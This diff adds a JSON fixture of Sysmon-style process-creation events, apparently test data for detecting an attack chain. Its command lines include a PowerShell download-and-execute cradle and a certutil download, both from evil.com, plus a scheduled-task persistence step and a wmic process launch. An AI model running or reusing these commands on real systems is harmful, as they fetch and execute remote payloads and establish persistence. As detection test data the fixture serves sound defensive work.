@@ -1,0 +1,41 @@
+[
+  {
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd.exe /c whoami",
+    "ProcessGuid": "{1111-aaaa}",
+    "ParentProcessGuid": "{0000-0000}",
+    "User": "DOMAIN\\admin"
+  },
+  {
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell -nop -c IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload')",
+    "ProcessGuid": "{2222-bbbb}",
+    "ParentProcessGuid": "{1111-aaaa}",
+    "User": "DOMAIN\\admin"
+  },
+  {
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil -urlcache -split -f http://evil.com/file.exe C:\\temp\\file.exe",
+    "ProcessGuid": "{3333-cccc}",
+    "ParentProcessGuid": "{2222-bbbb}",
+    "User": "DOMAIN\\admin"
+  },
+  {
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks /create /tn Update /tr C:\\temp\\file.exe /sc onlogon",
+    "ProcessGuid": "{4444-dddd}",
+    "ParentProcessGuid": "{3333-cccc}",
+    "User": "DOMAIN\\admin"
+  },
+  {
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wmic.exe",
+    "CommandLine": "wmic process call create calc.exe",
+    "ProcessGuid": "{5555-eeee}",
+    "User": "DOMAIN\\user"
+  }
+]
